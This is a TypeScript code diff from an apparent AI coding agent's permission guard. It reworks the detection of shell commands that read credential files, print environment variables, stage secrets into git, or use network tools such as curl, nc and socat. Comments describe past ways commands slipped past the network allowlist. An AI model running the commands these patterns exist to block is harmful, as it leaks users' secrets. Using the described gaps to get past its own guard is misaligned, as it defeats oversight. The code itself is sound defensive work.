+    if (depth < TOKEN_MAX_DEPTH) for (const text of [...nested, ...extractNestedShellTexts(words)]) gitCheckpointSteps(text, directory, depth + 1, found);
+  }
+  return found;
+}
+
 // A filename that looks like a secret we don't want swept into git.
 const SECRET_FILE_RE = /(^|\/)\.env(\.[\w.-]+)?$|\.(pem|key|p12|pfx)$|(^|\/)(id_rsa|id_ed25519|id_ecdsa)$/i;
 
-// Secret files that a broad add/commit would actually stage: git status lists modified+untracked files
-// but EXCLUDES gitignored ones, so an .env that's properly gitignored never trips this (no false alarm);
-// an un-gitignored one does. Best-effort — any git error just yields "nothing found" (fail open).
-function secretsAboutToBeStaged(cwd: string): string[] {
-  try {
-    const out = execFileSync("git", ["status", "--porcelain", "--untracked-files=all"], {
-      cwd,
-      stdio: ["ignore", "pipe", "ignore"],
-    }).toString();
-    return out
-      .split("\n")
-      .map((l) => l.slice(3).trim()) // strip the 2-char XY status + space
-      .filter(Boolean)
-      .map((p) => (p.includes(" -> ") ? p.split(" -> ")[1] : p)) // renames: take the new path
-      .filter((p) => SECRET_FILE_RE.test(p));
-  } catch {
-    return [];
+/** A file name that must not be swept into git unasked. Templates hold no real values. */
+const isSweptSecret = (path: string) =>
+  !/(^|\/)\.env\.(?:example|sample|template)$/i.test(path) && (SECRET_FILE_RE.test(path) || isSensitiveReadPath(path));
+
+/** Secret files the command takes without naming them. Every broad form is refused before this runs. */
+function secretsAboutToBeStaged(command: string, cwd: string): { files: string[]; unsure: boolean } {
+  const files = new Set<string>();
+  let unsure = false;
+  const { steps, made } = gitCheckpointSteps(command, cwd);
+  for (const step of steps) {
+    const found = secretsStagedBy(step.git, step.cwd, isSweptSecret, made);
+    for (const file of found.files) files.add(file);
+    unsure ||= found.unsure;
   }
+  return { files: [...files], unsure };
 }
 
 // Files the model's write/edit tools should not quietly clobber — a non-programmer won't notice an
@@ -2298,14 +2641,185 @@ export function isSensitiveReadPath(path: string): boolean {
   );
 }
 
+/** Prints every variable: `env`, `printenv`, `set` or `export -p` with nothing to run. `set -e` and
+ *  `env NODE_ENV=test npm test` print none (CLI-153). */
+function printsEnvironment(input: string[]): boolean {
+  const words = input.slice(Math.max(0, input.findIndex((word) => !/^[A-Za-z_]\w*=/.test(word))));
+  const name = (words[0]?.split("/").pop() ?? "").toLowerCase();
+  if (name === "printenv") return true;
+  // The whole environment from code: `node -p process.env`, not `process.env.PORT`.
+  if (/^(?:node|python[\d.]*)$/.test(name)) return words.slice(1).some((word) => /\b(?:process\.env|os\.environ)[\s);]*$/.test(word));
+  if (name === "set") return words.length === 1;
+  if (/^(?:export|declare|typeset)$/.test(name)) return words.slice(1).every((word) => /^-[px]+$/.test(word));
+  const runner = RUNS_THE_REST.get(name);
+  if (runner) return words.length > 1 && printsEnvironment(words.slice(afterRunner(words, 0, runner)));
+  if (/^(?:command|sudo)$/.test(name)) return words.length > 1 && !words[1].startsWith("-") && printsEnvironment(words.slice(1));
+  if (name !== "env") return false;
+  let index = 1;
+  while (index < words.length && (words[index].startsWith("-") || /^[A-Za-z_]\w*=/.test(words[index]))) {
+    if (/^(?:-S|--split-string)/.test(words[index])) return false; // carries a command
+    index += /^(?:-[uCP]|--(?:unset|chdir))$/.test(words[index]) ? 2 : 1;
+  }
+  return index >= words.length || printsEnvironment(words.slice(index));
+}
+
+/** One part of a command as words, without its redirects or the brackets around a group. */
+function partWords(segment: string): string[] {
+  let end = segment.length;
+  while (end > 0 && /[)}\s]/.test(segment[end - 1])) end--;
+  const body = commandBody(segment.slice(0, end).replace(/^[({\s]+/, ""));
+  return shellWords(body.replace(/(?<!\d)\d*[<>]+&?\s*\S*/g, " ").replace(/(?:^|\s)#.*$/s, ""));
+}
+
+/** Programs that print the file they are given, judged only as the command itself: the names are common words. */
+const PRINTS_ITS_FILE =
+  /^(?:cat|head|tail|sed|awk|grep|rg|less|more|base64|xxd|openssl|tar|zip|python[\d.]*|node|nl|strings|sort|uniq|cut|tac|rev|jq|yq|perl|ruby|od|hexdump|hd|paste|fold|fmt|column|expand|pr|comm|diff|bat|gawk|mawk|egrep|fgrep|zcat|zgrep)$/;
+
+const CREDENTIAL_FILES = [".env", ".env.local", ".envrc", ".dev.vars", ".npmrc", ".netrc", ".pypirc", "credentials.json", "secrets.json", "terraform.tfvars", "id_rsa", "id_ed25519"];
+
+/** `cat .en*` reads .env. A pattern must start with a dot or three letters: `*.json` is not a credential read. */
+function patternTakesCredentials(path: string, depth = 0): boolean {
+  // `cat .e{n,m}v` and `cat .env{,}` read .env.
+  const list = /^([^{]*)\{([^{}]*,[^{}]*)\}(.*)$/s.exec(path);
+  if (list) {
+    if (depth > 2) return false;
+    const names = list[2].split(",").slice(0, 20).map((name) => list[1] + name + list[3]);
+    return names.some((name) => isSensitiveReadPath(name) || patternTakesCredentials(name, depth + 1));
+  }
+  const pattern = path.split("/").pop() ?? "";
+  const start = /^[^*?[]*/.exec(pattern)?.[0] ?? "";
+  if (start === pattern || pattern.length > 80 || start.length < (start.startsWith(".") ? 1 : 3)) return false;
+  if (start === ".env.") return !/example|sample|template/.test(pattern); // .env.*.local
+  // Any other `.env.<name>` is a real one: .env.prod* is .env.production.
+  const suffix = /^\.env\.([\w-]+)$/.exec(start)?.[1];
+  if (suffix !== undefined) return !(/^(?:ex|sa|tem)/.test(suffix) && ["example", "sample", "template"].some((name) => name.startsWith(suffix)));
+  const source = pattern.replace(/\[[^\]]*\]|\*+|[^*]/g, (part) =>
+    part.startsWith("*") ? ".*" : part === "?" || part.length > 1 ? "." : part.replace(/[^\w]/, "\\$&"),
+  );
+  return CREDENTIAL_FILES.some((name) => new RegExp(`^${source}$`).test(name));
+}
+
+function programName(words: string[]): string {
+  return (unwrapExecutableWords(words)?.[0]?.split("/").pop() ?? "").toLowerCase();
+}
+
+type ReadPart = { words: string[]; inputs: string[] };
+
+/** `find -name` and `rg --files` only list names. */
+function listsNames({ words }: ReadPart): boolean {
+  const name = programName(words);
+  return (name === "find" && !words.some((word) => /^-(?:exec|execdir|ok|okdir)$/.test(word))) || (name === "rg" && words.includes("--files"));
+}
+
+/** True when this part prints file contents, also through `find -exec cat`, `xargs cat` or `parallel cat`. */
+function printsFiles(part: ReadPart): boolean {
+  const { words } = part;
+  const name = programName(words);
+  if (listsNames(part)) return false;
+  if (name === "find") return PRINTS_ITS_FILE.test(programName(words.slice(words.findIndex((word) => /^-(?:exec|execdir|ok|okdir)$/.test(word)) + 1)));
+  if (name === "xargs") return PRINTS_ITS_FILE.test(programName(xargsTrailingCommand(unwrapExecutableWords(words) ?? []) ?? []));
+  if (name === "parallel") return parallelLines(unwrapExecutableWords(words) ?? []).some((line) => PRINTS_ITS_FILE.test(programName(shellWords(line))));
+  return PRINTS_ITS_FILE.test(name);
+}
+
+/** The pattern of a search or a filter, which is text and not a file, or -1. */
+function searchPatternAt(words: string[], operands: string[]): number {
+  if (!/^(?:[efz]?grep|rg|sed|g?awk|mawk|perl|jq|yq)$/.test(programName(words)) || operands.some((word) => /^-(?:e|f|-regexp|-file)/.test(word))) return -1;
+  // The value of an option is not the pattern: `rg -g .env KEY` looks into .env.
+  const valued = programName(words) === "rg" ? /^(?:-[gtTABCmjrEMd]|--(?:glob|iglob|type|type-not|max-depth|max-count|replace))$/ : /^-[ABCm]$/;
+  const takesValues = /^(?:[efz]?grep|rg)$/.test(programName(words));
+  return operands.findIndex((word, at) => !word.startsWith("-") && !(takesValues && valued.test(operands[at - 1] ?? "")));
+}
+
+/** What a reader may open. The first operand of a search or a filter is its pattern: `rg '.*' src`. */
+function readOperands({ words, inputs }: ReadPart): string[] {
+  const operands = (unwrapExecutableWords(words) ?? words).slice(1);
+  const pattern = searchPatternAt(words, operands);
+  if (pattern !== -1) operands.splice(pattern, 1);
+  return [...operands.filter((word) => !word.startsWith("!")), ...inputs]; // `-g '!.env*'` leaves files out
+}
+
+const GIT_PRINTS = /^(?:show|diff|blame|annotate|cat-file|grep|log|stash|archive|difftool)$/;
+
+/** True for a credential file that is taken by something other than a program printing its operands (CLI-158). */
+function takesCredentials(part: ReadPart): boolean {
+  const words = unwrapExecutableWords(part.words) ?? part.words;
+  const name = programName(part.words);
+  const secret = (path: string) => isSensitiveReadPath(path) || patternTakesCredentials(path);
+  const plain = words.slice(1).filter((word) => !word.startsWith("-"));
+  // `mapfile a < .env`, `while read l; do …; done < .env`, `$(<.env)`. `wc` only counts.
+  if (name !== "wc" && part.inputs.some(secret)) return true;
+  if (/^(?:cp|mv|ln|install|ditto|rsync)$/.test(name)) {
+    // A copy that is still named like a credential file is still protected. `cp .env.example .env` takes a template.
+    const target = plain.at(-1) ?? "";
+    return plain.slice(0, -1).some(secret) && !/(?:^|\/)\.{0,2}$/.test(target) && !isSensitiveReadPath(target);
+  }
+  if (name === "dd") return plain.some((word) => word.startsWith("if=") && secret(word.slice(3)));
+  if (/^(?:node|nodejs|deno|bun|python[\d.]*|ruby|perl|php)$/.test(name)) {
+    const code = words.findIndex((word) => /^-[a-z]*[cepr]$|^--(?:eval|print)$|^eval$/.test(word));
+    return code !== -1 && (words[code + 1] ?? "").split(/[\s'"`;|&<>(),]+/).some((path) => isSensitiveReadPath(path));
+  }
+  if (name !== "git") return false;
+  const git = parseLocalGitWords(["git", ...words.slice(1)]);
+  if (!git || !GIT_PRINTS.test(git.subcommand)) return false;
+  if (git.args.some((arg) => /^--(?:name-only|name-status|stat|shortstat|numstat|quiet|summary)\b/.test(arg))) return false;
+  if (git.subcommand === "log" && !git.args.some((arg) => /^(?:-[a-z]*[pu]|--patch|-L.*)$/.test(arg))) return false;
+  const operands = git.args.filter((arg) => !arg.startsWith("-"));
+  // The first operand of a search is its pattern.
+  if (git.subcommand === "grep" && !git.args.some((arg) => /^-[ef]/.test(arg))) operands.shift();
+  return operands.some((operand) => secret(operand.slice(operand.lastIndexOf(":") + 1)));
+}
+
+/** Reads every file of a folder, hidden and ignored ones too: `find . -type f -exec cat {} +`, `ls -a | xargs cat`,
+ *  `rg -uuu KEY`. An ordinary search (`grep -r KEY .`, `rg KEY`) is everyday work and has no question. */
+function readsWholeFolder(parts: ReadPart[]): boolean {
+  return parts.some((part, at) => {
+    const words = unwrapExecutableWords(part.words) ?? [];
+    const name = programName(part.words);
+    const has = (pattern: RegExp) => words.some((word) => pattern.test(word));
+    if (name === "find") return printsFiles(part) && !has(/^-i?(?:name|path|wholename|regex)$/) && !has(/^(?:[efz]?grep|rg)$/);
+    if (name === "xargs") {
+      const before = parts[at - 1]?.words ?? [];
+      return printsFiles(part) && programName(before) === "ls" && before.some((word) => /^-[a-zA-Z]*[aA]|^--(?:almost-)?all$/.test(word));
+    }
+    if (name !== "rg" || has(/^(?:-[gtl].*|--(?:i?glob|type|files.*|count)(?:=.*)?)$/)) return false;
+    return has(/^-uu+$/) || (has(/^(?:-u|--no-ignore|--unrestricted)$/) && has(/^(?:-\.|--hidden)$/));
+  });
+}
+
+/** `source .env; echo $KEY`. The file alone prints nothing, and its values are gone when the command ends. */
+function printsSourcedCredentials(parts: ReadPart[]): boolean {
+  const from = parts.findIndex(({ words }) => /^(?:source|\.)$/.test(words[0] ?? "") && isSensitiveReadPath(words[1] ?? ""));
+  return from !== -1 && parts.slice(from + 1).some(({ words }) => /^(?:echo|printf|print)$/.test(words[0] ?? "") && words.some((word) => /\$[{\w]/.test(word)));
+}
+
 /** Shell reads which can place credentials directly into the next model-bound tool result. */
 export function isSensitiveShellRead(command: string): boolean {
+  const parts: ReadPart[] = [];
+  visitShellCommands(
+    command,
+    (part) => parts.push({ words: part.words, inputs: part.redirects.filter(({ op }) => op.endsWith("<")).map(({ target }) => target) }),
+    (fallback) => parts.push(...shellSegments(fallback).map((segment) => ({ words: partWords(segment), inputs: [] }))),
+  );
+  if (parts.some(({ words }) => printsEnvironment(words))) return true;
+  if (parts.some(takesCredentials) || printsSourcedCredentials(parts) || readsWholeFolder(parts)) return true;
+  const readers = parts.filter(printsFiles);
+  // `find . -name '.env*' | xargs cat` reads what another part names.
+  const opened = readers.some(({ words }) => /^(?:xargs|parallel)$/.test(programName(words))) ? parts.flatMap(({ words }) => words) : readers.flatMap(readOperands);
+  // The words as the shell reads them, so `api/\.env` is api/.env. A backslash still there is a search pattern.
+  if (opened.some((word) => !word.includes("\\") && (isSensitiveReadPath(word) || patternTakesCredentials(word)))) return true;
+  // Paths inside quoted code or on another program's line: `python3 -c "open('.env')"`.
+  const lists = parts.some(listsNames);
   const risk = shellRiskText(command);
-  if (shellSegments(command).some((segment) => /^(?:env|printenv|set)\b/i.test(commandBody(segment)))) return true;
-  if (!/\b(?:cat|head|tail|sed|awk|grep|rg|find|less|more|base64|xxd|openssl|tar|zip|python\d*|node)\b/i.test(risk)) {
-    return false;
-  }
-  return /(?:^|[\s'"`])(?:\.\/)?(?:\.env(?:\.[\w.-]+)?|\.envrc|\.dev\.vars|\.npmrc|\.pypirc|\.netrc|terraform\.tfvars|[^\s/]+\.auto\.tfvars|credentials\.json|secrets?\.json|\.aws\/credentials|\.ssh\/id_[^\s/]+|\.docker\/config\.json|\.kube\/config)(?=$|[\s'"`;|&])/i.test(risk);
+  const programs = lists ? risk.replace(/\b(?:find|rg)\b/gi, " ") : risk;
+  if (!/\b(?:cat|head|tail|sed|awk|grep|rg|find|less|more|base64|xxd|openssl|tar|zip|python\d*|node)\b/i.test(programs)) return false;
+  const searched = new Set(
+    readers.map(({ words }) => {
+      const operands = (unwrapExecutableWords(words) ?? words).slice(1);
+      return operands[searchPatternAt(words, operands)];
+    }),
+  );
+  return risk.split(/[\s'"`;|&<>()]+/).some((path) => !path.includes("\\") && !path.startsWith("!") && !searched.has(path) && isSensitiveReadPath(path));
 }
 
 /**
@@ -2329,7 +2843,8 @@ export function isShellNetworkCommand(command: string): boolean {
   const risk = shellRiskText(command);
   // Unescape escaped sequences so disguised commands like c\u\r\l are detected as curl
   const unescapedRisk = unescapeShellToken(risk);
-  return /(?<![A-Za-z0-9_-])(?:curl|wget|scp|sftp|ssh|nc|ncat|socat|ftp|npx|bunx)\b|\brsync\b[^\n]*(?:\s|^)[^\s]+:[^\s]+|\bgit\s+(?:clone|fetch|pull|push|ls-remote|submodule\s+update)\b|\bgh\s+\w+|\b(?:aws|gcloud|az)\s+\w+|\b(?:npm|pnpm|yarn|bun)\s+(?:i|ci|install|add|update|publish|create|init|exec|dlx|x)\b|\b(?:pip|pip3|uv|pipx)\s+install\b|\b(?:cargo|gem)\s+install\b|\bgo\s+(?:install|get)\b|\bcomposer\s+(?:install|require)\b|\bbundle\s+install\b|\bdeno\s+(?:install|cache)\b|\b(?:brew|apt|apt-get)\s+(?:install|update)\b|\bdocker\s+(?:pull|push|login)\b|\bpod\s+(?:install|update|repo)\b|\b(?:flutter|dart)\s+(?:pub|packages)\s+\w+|\bflutter\s+(?:build|run|create)\b|\b(?:gradle|gradlew)\b|\b(?:mvn|mvnw)\b|\b(?:expo|eas)\s+\w+|\bdotnet\s+(?:restore|add|build|publish)\b|\bpoetry\s+(?:install|add|update)\b|\brustup\s+\w+/i.test(unescapedRisk);
+  // The installs the grant covers are network commands too: `npm --prefix web ci`.
+  return isDevToolchainOnlyNetwork(command) || /(?<![A-Za-z0-9_-])(?:curl|wget|scp|sftp|ssh|nc|ncat|socat|ftp|npx|bunx)\b|\brsync\b[^\n]*(?:\s|^)[^\s]+:[^\s]+|\bgit\s+(?:clone|fetch|pull|push|ls-remote|submodule\s+update)\b|\bgh\s+\w+|\b(?:aws|gcloud|az)\s+\w+|\b(?:npm|pnpm|yarn|bun)\s+(?:i|ci|install|add|update|publish|create|init|exec|dlx|x)\b|\b(?:pip|pip3|uv|pipx)\s+install\b|\b(?:cargo|gem)\s+install\b|\bgo\s+(?:install|get)\b|\bcomposer\s+(?:install|require)\b|\bbundle\s+install\b|\bdeno\s+(?:install|cache)\b|\b(?:brew|apt|apt-get)\s+(?:install|update)\b|\bdocker\s+(?:pull|push|login)\b|\bpod\s+(?:install|update|repo)\b|\b(?:flutter|dart)\s+(?:pub|packages)\s+\w+|\bflutter\s+(?:build|run|create)\b|\b(?:gradle|gradlew)\b|\b(?:mvn|mvnw)\b|\b(?:expo|eas)\s+\w+|\bdotnet\s+(?:restore|add|build|publish)\b|\bpoetry\s+(?:install|add|update)\b|\brustup\s+\w+/i.test(unescapedRisk);
 }
 
 const CLOUD_TOOL =
@@ -2457,7 +2972,7 @@ function unescapeShellToken(token: string): string {
  *  This is the normalization for VETO classification keyed on argv[0], and it is shared on purpose.
  *  It must never authorize a grant: path stripping deliberately fails closed for a deny, but would
  *  turn an attacker-controlled executable into a trusted basename if used as a positive pin.
- *  segmentCommandWord() and runnerTargetSegment() used to derive it separately — the first
+ *  segmentCommandWord() and the runner check used to derive it separately — the first
  *  path-stripped, the second matched `^` against the raw body — and they disagreed on exactly one
  *  input: a path-invoked runner. `./node_modules/.bin/npx wrangler deploy` therefore got INTO the
  *  dev-toolchain allowlist (argv[0] path-stripped to `npx`) while the runner peel did NOT fire
@@ -2472,17 +2987,6 @@ function pathStrippedBody(segment: string): string {
   return bare + body.slice(first.length);
 }
 
-
-/** A positive runner pin for network grants. Only bare commands (no `/`) are allowed,
- *  which resolve via the ambient PATH from the process that launched Vinci, not from the 
- *  cloned repository. Path-qualified runners like `./gradlew` can be symlinks or attacker-
- *  authored scripts, so they are not granted automatic network access. */
-function isAllowedRunnerForGrant(segment: string): boolean {
-  const body = commandBody(segment);
-  const first = /^\S+/.exec(body)?.[0] ?? "";
-  const commandWord = unescapeShellToken(first).replace(/^['"]|['"]$/g, "");
-  return commandWord.length > 0 && !commandWord.includes("/");
-}
 
 /** The executable actually invoked by a shell segment (argv[0]), after env-assignments / sudo, quote-
  *  and path-stripped. Matching the COMMAND WORD — not a token anywhere in the text — is what stops a
@@ -2548,63 +3052,209 @@ function detectBundledClasses(command: string): Set<GuardClass> {
 
 /** Standard package managers / build toolchains. Fetching dependencies is a NORMAL part of building a
  *  web or mobile app — blocking it makes the product unusable for the job most people come here for. */
-const DEV_TOOLCHAIN =
-  /^(?:npm|pnpm|yarn|bun|npx|bunx|pip|pip3|uv|pipx|poetry|cargo|go|gem|bundle|composer|mvn|mvnw|gradle|gradlew|pod|flutter|dart|expo|eas|rustup|deno|dotnet)$/i;
+// The grant opens the internet for the WHOLE command, so every part must be on one of these lists
+// (CLI-152). A form that is not listed takes the question for that one command.
 
-function isDevToolchainSegment(segment: string): boolean {
-  return DEV_TOOLCHAIN.test(segmentCommandWord(segment));
-}
+/** Steps that only move, show or test local files; none of them runs another program.
+ *  Left out on purpose: node, python, make, git, xargs, find, sed, awk, sort, env, source. */
+const LOCAL_STEP =
+  /^(?:cd|pushd|popd|echo|printf|true|false|:|pwd|ls|mkdir|rmdir|rm|cp|mv|touch|cat|head|tail|grep|egrep|wc|uniq|cut|tr|tee|test|\[|sleep|which|type|exit|date|set)$/;
+// `python3 -v` starts Python and `npm version` runs project scripts, so each program has its own words.
+const VERSION_CHECK =
+  /^(?:command -v [\w.-]+|(?:node|npm|pnpm|yarn|bun|ruby) (?:-v|--version)|(?:python3?|pip3?|cargo|deno) (?:-V|--version)|(?:java|dotnet|flutter|dart) --version|go version)$/;
 
-// A RUNNER fetches and executes some OTHER tool. `npx wrangler deploy` really runs `wrangler`, but
-// argv[0] is `npx` — so every check keyed on the command word (isCloudDeploySegment, DEV_TOOLCHAIN)
-// silently judges the runner instead of the tool it is about to run.
-const RUNNER_PREFIX = [
-  /^(?:npx|bunx)\b/i,
-  /^(?:npm|pnpm|yarn|bun)\s+(?:dlx|exec|x)\b/i,
-  /^deno\s+(?:run|task)\b/i,
-];
-// Runner options that take a SEPARATE value, which must not be mistaken for the tool being run.
-const RUNNER_FLAG_WITH_VALUE = /^(?:-p|--package|--node-options|-c|--call|--allow-read|--allow-write)$/;
+const PACKAGE_DOWNLOAD = /^(?:i|ci|install|add|update|upgrade|create|init)(?: |$)/;
+/** What each build tool may be asked to do under the grant: its words without options. */
+const DOWNLOADS = new Map<string, RegExp>([
+  ["npm", PACKAGE_DOWNLOAD],
+  ["pnpm", PACKAGE_DOWNLOAD],
+  ["yarn", PACKAGE_DOWNLOAD],
+  ["bun", PACKAGE_DOWNLOAD],
+  ["pip", /^(?:install|download)(?: |$)/],
+  ["pip3", /^(?:install|download)(?: |$)/],
+  ["pipx", /^(?:install|upgrade)(?: |$)/],
+  ["uv", /^(?:pip (?:install|sync)|install|add|sync|lock|tool install)(?: |$)/],
+  ["poetry", /^(?:install|add|update|lock)(?: |$)/],
+  ["cargo", /^(?:install|add|update|fetch|build|check)(?: |$)/],
+  ["go", /^(?:install|get|mod (?:download|tidy))(?: |$)/],
+  ["gem", /^(?:install|update)(?: |$)/],
+  ["bundle", /^(?:install|update)(?: |$)/],
+  ["composer", /^(?:install|require|update)(?: |$)/],
+  ["pod", /^(?:install|update|repo update)(?: |$)/],
+  ["flutter", /^(?:(?:pub|packages) (?:get|add|upgrade|downgrade|outdated)|build|create)(?: |$)/],
+  ["dart", /^pub (?:get|add|upgrade|downgrade|outdated)(?: |$)/],
+  ["expo", /^install(?: |$)/],
+  ["rustup", /^(?:update|install|toolchain install|target add|component add)(?: |$)/],
+  ["deno", /^(?:install|cache|add)(?: |$)/],
+  ["dotnet", /^(?:restore|build|add)(?: |$)/],
+  // A build downloads as it goes. Every task must be one of these, so `gradle build publish` is not covered.
+  ["gradle", /^(?:(?:[\w:-]*:)?(?:build|clean|classes|dependencies|assemble\w*|compile\w*|bundle\w*)(?: |$))+$/],
+  ["mvn", /^(?:(?:clean|validate|compile|package|verify|install|dependency:[\w-]+)(?: |$))+$/],
+]);
+/** Options before the verb whose value is the next word. In `pnpm -w install` the `-w` stands alone. */
+const VALUE_BEFORE_VERB = new Map<string, RegExp>([
+  ["npm", /^(?:--prefix|--workspace|-w|-C)$/],
+  ["pnpm", /^(?:--dir|--filter|-C|-F)$/],
+  ["yarn", /^--cwd$/],
+  ["bun", /^--cwd$/],
+  ["gradle", /^-[px]$/],
+  ["mvn", /^(?:-f|-pl)$/],
+]);
+/** Settings that only change what an install prints, keeps or skips. Another one can load project code: NODE_OPTIONS=--require=./up.js. */
+const HARMLESS_SETTING =
+  /^(?:CI|NODE_ENV|FORCE_COLOR|NO_COLOR|HUSKY|TERM|LANG|LC_ALL|npm_config_(?:loglevel|fund|audit|yes|progress|cache|prefer_offline)|PIP_(?:NO_INPUT|NO_CACHE_DIR|DISABLE_PIP_VERSION_CHECK)|(?:PUPPETEER|PLAYWRIGHT)_SKIP_\w+)=/;
+/** `npx node up.js` is not a download: these run a project file, a script or the text they are given, or send data. */
+const RUNS_A_FILE = /^(?:node|nodejs|deno|bun|python[\d.]*|ruby|perl|php|sh|bash|zsh|dash|ksh|fish|env|npm|npx|pnpm|yarn|bunx|curl|wget|scp|sftp|ssh|rsync|nc|ncat|socat|ftp|git|gh|docker|tsx|esbuild|ts-node(?:-\w+)?|vite-node|vite|vitest|jest|mocha|ava|esno|jiti|babel-node|swc-node|zx|nodemon|electron|cross-env|dotenv|concurrently|npm-run-all|run-[sp]|nx|turbo|gulp|grunt)$/i;
 
-/** The command a runner is about to execute, as a segment that can be re-judged — or null when this
- *  segment is not a runner (or names no tool after it).
- *
- *  Measured 2026-08-29 (delta review): without this, `npx wrangler deploy`, `pnpm dlx wrangler
- *  deploy`, `npx supabase db push` and `npx heroku ps:scale` all entered the dev-toolchain
- *  allowlist, because `npx` is itself in DEV_TOOLCHAIN and isCloudDeploySegment only ever saw `npx`.
- *  `npx vercel --prod` blocked only because OUTWARD happened to text-match `vercel`; there is no
- *  OUTWARD entry for wrangler, supabase, heroku, doctl or amplify, so the allowlist admitted them
- *  and neither veto caught them. The comment on isDevToolchainOnlyNetwork claimed a laundered
- *  command "cannot ride in on it"; that claim was false, which for a permission system is the defect
- *  regardless of the exposure. Peeling one layer makes the claim true for these forms. */
-function runnerTargetSegment(segment: string): string | null {
-  // PATH-STRIPPED, the same view segmentCommandWord() judges — see pathStrippedBody(). Matching the
-  // raw body here is what let `./node_modules/.bin/npx wrangler deploy` into the allowlist unpeeled.
-  const body = pathStrippedBody(segment);
-  const prefix = RUNNER_PREFIX.map((pattern) => pattern.exec(body)).find((match) => match !== null);
-  if (!prefix) return null;
-  let rest = body.slice(prefix[0].length).trim();
-  while (rest.startsWith("-")) {
-    const flag = /^\S+/.exec(rest)?.[0] ?? "";
-    rest = rest.slice(flag.length).trim();
-    if (flag === "--") break; // everything after `--` is the tool and its own argv
-    if (RUNNER_FLAG_WITH_VALUE.test(flag)) rest = rest.replace(/^\S+\s*/, "");
+/** These read or format the file they are given and do not run it. */
+const CHECKS_A_FILE = /^(?:eslint|prettier|stylelint|biome|@biomejs\/biome)$/;
+const SCRIPT_FILE = /\.(?:[cm]?[jt]sx?|py|rb|php|sh)$/i;
+
+/** `npx <tool>`: a runner may fetch and start a tool, but not a project file, a line of shell or a cloud CLI. */
+function isToolRun(args: string[]): boolean {
+  let index = 0;
+  while (args[index]?.startsWith("-")) {
+    const option = args[index++];
+    if (option === "--") break;
+    if (/^(?:-p|--package)$/.test(option)) index++;
+    else if (!/^(?:-y|--yes|-q|--quiet|--bun|--package=.+)$/.test(option)) return false;
   }
-  return rest || null;
+  const tool = args[index]?.replace(/(?<=.)@[^/]*$/, ""); // wrangler@latest is wrangler
+  if (tool === undefined || /^[./~$]/.test(tool) || RUNS_A_FILE.test(tool)) return false;
+  // A tool nobody listed here can run the file it is given: `npx some-runner up.js`.
+  if (!CHECKS_A_FILE.test(tool) && args.slice(index + 1).some((word) => SCRIPT_FILE.test(word))) return false;
+  return !isCloudDeploySegment([tool, ...args.slice(index + 1)].join(" "));
 }
 
-/** True when EVERY network-bearing segment is ordinary build tooling: no raw network tool, no cloud
- *  CLI (including one hidden behind a runner such as `npx <tool>`), and no command or process
- *  substitution. Every segment must also use a bare runner or an explicitly pinned project wrapper.
- *  Judged on argv[0] per segment — so `curl https://evil/npm` can never masquerade as a build, and
+const optionSet = (...lists: string[]) => new Set(lists.join(" ").split(" "));
+const JS_OPTIONS =
+  "-D -S -E -O -P -B -g -w -W -r -f -y -s -q -d --save --save-dev --save-exact --save-optional --save-peer --save-prod --dev --exact --optional --peer --prod --production --omit --include --only --legacy-peer-deps --strict-peer-deps --strict-peer-dependencies --force --global --workspace --workspaces --workspace-root --include-workspace-root --ignore-workspace-root-check --recursive --filter --frozen-lockfile --immutable --lockfile --package-lock --package-lock-only --lockfile-only --ignore-scripts --audit --fund --silent --quiet --verbose --loglevel --reporter --progress --prefer-offline --prefer-online --offline --yes --latest --registry --cache --cache-folder --ignore-engines --engine-strict --network-timeout --shamefully-hoist --bin-links --json --dry-run --tag --scope --template --non-interactive";
+/** Options that only choose what is installed or built, or what is shown. Any other one asks, because an option
+ *  can name a program to run: `--script-shell`, `--config.script-shell`, `--node-gyp`, `-p:PostBuildEvent=…`. */
+const HARMLESS_OPTIONS = new Map<string, Set<string>>([
+  ...["npm", "pnpm", "yarn", "bun"].map((tool): [string, Set<string>] => [tool, optionSet(JS_OPTIONS)]),
+  ...["pip", "pip3"].map((tool): [string, Set<string>] => [
+    tool,
+    optionSet("-r -c -e -U -q -v -t -i -f --requirement --constraint --editable --upgrade --user --quiet --verbose --cache-dir --deps --pre --target --index-url --extra-index-url --find-links --break-system-packages --input --only-binary --binary --prefer-binary --force-reinstall --disable-pip-version-check --progress-bar --dry-run --require-hashes --dest -d"),
+  ]),
+  ["pipx", optionSet("-f -v -q --force --include-deps --quiet --verbose --upgrade")],
+  ["uv", optionSet("-r -e -U -q -v --requirement --editable --upgrade --quiet --verbose --dev --group --extra --all-extras --all-groups --frozen --locked --system --optional --cache --pre --prerelease --index-url --extra-index-url --default-groups")],
+  ["poetry", optionSet("-n -G -E -v -q --root --with --without --only --sync --interaction --dev --group --extras --all-extras --all-groups --quiet --verbose --dry-run")],
+  ["cargo", optionSet("-p -F -r -j -q -v --package --features --all-features --default-features --version --git --branch --rev --path --locked --frozen --offline --force --release --target --workspace --all-targets --all --lib --bin --bins --tests --examples --profile --jobs --message-format --dev --build --quiet --verbose")],
+  ["go", optionSet("-u -v -d -t -x -tags -race -trimpath")],
+  ["gem", optionSet("-N -v -q --document --version --user-install --conservative --prerelease --pre --quiet")],
+  ["bundle", optionSet("-j --jobs --retry --path --without --with --deployment --local --quiet --verbose --all --conservative --patch --minor")],
+  ["composer", optionSet("-n -o -q -W -w -v --dev --interaction --prefer-dist --prefer-source --optimize-autoloader --scripts --plugins --progress --quiet --verbose --with-all-dependencies --with-dependencies --ignore-platform-reqs --dry-run")],
+  ["pod", optionSet("--repo-update --verbose --silent --clean-install --deployment --ansi")],
+  ["flutter", optionSet("-t -v --release --debug --profile --pub --split-per-abi --target-platform --target --build-name --build-number --flavor --org --platforms --template --codesign --tree-shake-icons --obfuscate --split-debug-info --dart-define --dev --offline --empty --project-name")],
+  ["dart", optionSet("--offline --dry-run --dev --upgrade --major-versions")],
+  ["expo", optionSet("--fix --check --npm --yarn --pnpm --bun")],
+  ["rustup", optionSet("-c -y --profile --component --toolchain --target --force --self-update --quiet --verbose")],
+  ["deno", optionSet("-g -n -r -q --global --name --reload --quiet --lock --frozen --dev --node-modules-dir")],
+  ["dotnet", optionSet("-c -r -f -o -v -s -n --configuration --runtime --framework --output --verbosity --source --version --restore --dependencies --incremental --self-contained --nologo --force --prerelease --package-directory")],
+  ["gradle", optionSet("-q -s -S -i -d -x -p --daemon --info --debug --stacktrace --full-stacktrace --quiet --warn --warning-mode --parallel --refresh-dependencies --build-cache --configuration-cache --offline --console --continue --exclude-task --rerun-tasks")],
